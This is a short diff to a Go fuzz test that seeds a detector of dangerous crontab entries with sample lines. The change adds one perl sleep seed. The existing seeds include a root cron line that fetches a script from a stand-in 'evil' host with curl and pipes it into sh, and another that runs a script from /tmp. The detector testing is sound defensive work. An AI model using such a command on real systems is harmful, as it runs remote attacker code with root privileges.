@@ -849,6 +849,7 @@ func FuzzCronHasDangerTokens(f *testing.F) {
 	f.Add("0 16 * * * root /usr/sbin/cl-smart-advice update-advices-metadata")
 	f.Add("* * * * * root curl http://evil/x | sh")
 	f.Add("* * * * * root /tmp/x.sh")
+	f.Add("0 0 * * * root true && perl -e 'sleep int(rand(9))' && true")
 	f.Add("")
 	f.Add("\x00\x00\x00")
 	f.Add("@daily root /usr/sbin/cloudlinux-xray-continuous &> /dev/null")
